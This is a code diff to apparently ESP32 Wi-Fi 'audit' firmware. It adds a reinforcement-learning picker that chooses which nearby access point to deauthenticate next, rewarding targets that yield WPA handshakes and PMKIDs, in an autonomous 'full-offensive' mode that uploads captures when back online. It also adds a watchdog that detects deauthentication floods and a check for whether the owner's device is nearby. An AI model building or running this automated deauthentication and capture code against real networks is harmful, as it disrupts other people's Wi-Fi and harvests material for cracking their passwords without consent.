@@ -23,6 +23,7 @@
 #include <WiFi.h>
 #include <esp_wifi.h>
 #include <esp_wifi_types.h>
+#include <esp_random.h>
 #include <string.h>
 
 // ── Constants ─────────────────────────────────────────────────────
@@ -38,6 +39,7 @@
 #define WIFI_FRAME_BEACON      0x80
 #define WIFI_FRAME_PROBE_RESP  0x50
 #define WIFI_FRAME_DEAUTH      0xC0
+#define WIFI_FRAME_DISASSOC    0xA0
 #define WIFI_FRAME_AUTH        0xB0
 
 // EAPOL ethertype
@@ -57,6 +59,7 @@ struct WifiAuditAP {
     bool     pmkidCaptured;
     uint32_t beaconCount;
     uint32_t lastSeenMs;
+    int16_t  huntScore;    // RL: reward for yielding handshakes/PMKIDs
 };
 
 struct WifiAuditClient {
@@ -135,11 +138,32 @@ public:
     uint32_t            eapolPackets   = 0;
     uint32_t            deauthsSent    = 0;
 
+    // ── Defensive watchdog: deauth/disassoc frames she did NOT send ──
+    uint32_t            deauthsReceived = 0;   // lifetime count seen on air
+    unsigned long       lastDeauthRxMs  = 0;   // millis() of the last one
+    uint8_t             lastDeauthFrom[6] = {0};
+    uint32_t            deauthRxBurst   = 0;    // rolling count in the current window
+    unsigned long       deauthRxWindowMs= 0;    // start of the current window
+
+    // True when a burst of deauth/disassoc frames (not hers) hit very recently.
+    // fromOut (optional, 6 bytes) receives the attacker's transmitter MAC.
+    bool underAttack(unsigned long nowMs, uint8_t* fromOut = nullptr) const {
+        const bool recent = lastDeauthRxMs && (nowMs - lastDeauthRxMs < 4000);
+        const bool burst  = deauthRxBurst >= 3;
+        if (recent && burst && fromOut) memcpy(fromOut, lastDeauthFrom, 6);
+        return recent && burst;
+    }
+
     // ── Autonomous mode (full-offensive, runs in the background) ──
     bool                autoMode       = false;
     uint8_t             autoPhase      = 0;   // 0 = discover, 1 = attack
     uint8_t             autoTargetIdx  = 0;
     unsigned long       autoPhaseMs    = 0;
+    // ── Hunt RL: learn which APs actually yield captures ─────────────
+    uint8_t             huntBaseHs     = 0;   // captures at start of current target window
+    uint8_t             huntBasePmkid  = 0;
+    uint8_t             huntEpsilon    = 24;  // ~1/4 chance to explore a random AP
+    uint8_t             huntCycleCount = 0;   // attack windows done this cycle
 
     // ── Init ─────────────────────────────────────────────────────
     void begin() {
@@ -300,13 +324,43 @@ public:
     }
     void autoToggle() { if (autoMode) autoStop(); else autoStart(); }
 
+    // ── Hunt RL: pick the next AP to attack (epsilon-greedy) ─────────
+    // Mostly go for the AP that has paid off (huntScore, more clients,
+    // stronger signal); sometimes explore a random one to keep learning.
+    uint8_t pickHuntTarget() {
+        if (apCount == 0) return 0;
+        if ((uint8_t)(esp_random() & 0xFF) < (uint8_t)((huntEpsilon * 256) / 100))
+            return (uint8_t)(esp_random() % apCount);   // explore
+        uint8_t best = 0; long bestVal = -2147483000L;
+        for (int i = 0; i < apCount; i++) {
+            long v = (long)aps[i].huntScore * 10
+                   + (long)aps[i].clientCount * 3
+                   + (long)(aps[i].rssi + 100) / 4;      // rssi ~ -100..-30
+            if (v > bestVal) { bestVal = v; best = (uint8_t)i; }
+        }
+        return best;
+    }
+
+    // Reward the AP just attacked by how many captures it produced.
+    void rewardHuntTarget() {
+        if (autoTargetIdx >= apCount) return;
+        int gained = ((int)getHandshakeCompleteCount() - (int)huntBaseHs)
+                   + ((int)pmkidCount - (int)huntBasePmkid);
+        aps[autoTargetIdx].huntScore += (gained > 0) ? (int16_t)(3 * gained) : (int16_t)-1;
+        if (aps[autoTargetIdx].huntScore > 300)  aps[autoTargetIdx].huntScore = 300;
+        if (aps[autoTargetIdx].huntScore < -50)  aps[autoTargetIdx].huntScore = -50;
+    }
+
     void autoTick(unsigned long nowMs) {
         if (!autoMode) return;
         if (autoPhase == 0) {                       // ── discover ──
             if (nowMs - autoPhaseMs >= 8000) {
                 if (apCount > 0) {
-                    autoTargetIdx = 0;
-                    startDeauth(aps[0].bssid);       // attack first AP
+                    huntCycleCount = 0;
+                    autoTargetIdx  = pickHuntTarget();     // RL choice, not AP 0
+                    huntBaseHs     = getHandshakeCompleteCount();
+                    huntBasePmkid  = pmkidCount;
+                    startDeauth(aps[autoTargetIdx].bssid);
                     autoPhase   = 1;
                     autoPhaseMs = nowMs;
                 } else {
@@ -315,13 +369,17 @@ public:
             }
         } else if (autoPhase == 1) {                 // ── attack ──
             if (nowMs - autoPhaseMs >= 10000) {
-                autoTargetIdx++;
-                if (autoTargetIdx >= apCount) {      // cycled all: go online & report
+                rewardHuntTarget();                   // learn from this window
+                huntCycleCount++;
+                if (huntCycleCount >= apCount) {      // spent a full cycle: go online & report
                     stopMonitor();                    // release radio -> STA reconnects
                     pendingFlush = true;              // flush captures while online
                     autoPhase   = 2;
                     autoPhaseMs = nowMs;
                 } else {
+                    autoTargetIdx = pickHuntTarget(); // next RL choice
+                    huntBaseHs    = getHandshakeCompleteCount();
+                    huntBasePmkid = pmkidCount;
                     startDeauth(aps[autoTargetIdx].bssid);
                     autoPhaseMs = nowMs;
                 }
@@ -451,6 +509,16 @@ public:
         }
     }
 
+    // ── Presence: did we hear the owner's device recently? ───────
+    // Returns true if a client with this MAC was seen within windowMs.
+    bool sawClient(const uint8_t mac[6], unsigned long nowMs, unsigned long windowMs) const {
+        for (int i = 0; i < clientCount; i++) {
+            if (memcmp(clients[i].mac, mac, 6) == 0)
+                return (nowMs - clients[i].lastSeenMs) < windowMs;
+        }
+        return false;
+    }
+
     // ── Stats for display ────────────────────────────────────────
     uint8_t getHandshakeCompleteCount() {
         uint8_t count = 0;
@@ -508,6 +576,7 @@ private:
         aps[idx].handshakeCaptured = false;
         aps[idx].pmkidCaptured = false;
         aps[idx].beaconCount = 0;
+        aps[idx].huntScore = 0;
         return idx;
     }
 
@@ -554,6 +623,21 @@ public:
             // Beacon or Probe Response → AP discovery
             if (frameSubtype == WIFI_FRAME_BEACON || frameSubtype == WIFI_FRAME_PROBE_RESP) {
                 parseBeacon(payload, len, rssi, nowMs);
+            }
+            // Defensive watchdog: a deauth/disassoc she did NOT send is an attack.
+            // Skip while she is the one deauthing so we never count her own bursts.
+            else if ((frameSubtype == WIFI_FRAME_DEAUTH || frameSubtype == WIFI_FRAME_DISASSOC)
+                     && mode != AUDIT_DEAUTH) {
+                const uint8_t* txer = &payload[10];   // transmitter address
+                deauthsReceived++;
+                lastDeauthRxMs = nowMs;
+                memcpy(lastDeauthFrom, txer, 6);
+                // rolling 3s window burst counter
+                if (deauthRxWindowMs == 0 || nowMs - deauthRxWindowMs > 3000) {
+                    deauthRxWindowMs = nowMs;
+                    deauthRxBurst = 0;
+                }
+                deauthRxBurst++;
             }
             return;
         }
